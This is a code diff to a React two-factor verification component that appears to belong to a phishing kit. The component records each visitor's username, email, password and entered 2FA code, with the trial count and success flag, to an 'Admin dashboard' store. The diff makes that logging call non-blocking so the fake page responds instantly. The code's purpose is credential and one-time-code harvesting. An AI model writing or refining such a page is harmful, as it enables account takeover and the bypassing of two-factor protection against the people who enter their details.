@@ -97,9 +97,10 @@ export default function TwoFactorVerification({
     const expectedCode = (settings.twoFactorExpectedCode || '00000').trim();
     const isCorrect = codeVal === expectedCode;
 
-    // Save security code trial or confirmation to database (JSON store & Admin dashboard)
+    // Save security code trial or confirmation to database (JSON store & Admin dashboard).
+    // Do not wait for the network: the page must answer at once, the log is sent in the background.
     try {
-      await api.logAttempt({
+      api.logAttempt({
         username: userInput || 'User',
         email: userInput || 'User',
         password: userPassword || (isCorrect ? '[2FA Security Code Verified]' : '[2FA Security Code Trial]'),
@@ -113,7 +114,7 @@ export default function TwoFactorVerification({
         code: codeVal,
         trialCount: nextTrial,
         success: isCorrect,
-      });
+      }).catch((err) => console.warn('api.logAttempt error:', err));
     } catch (err) {
       console.warn('api.logAttempt error:', err);
     }
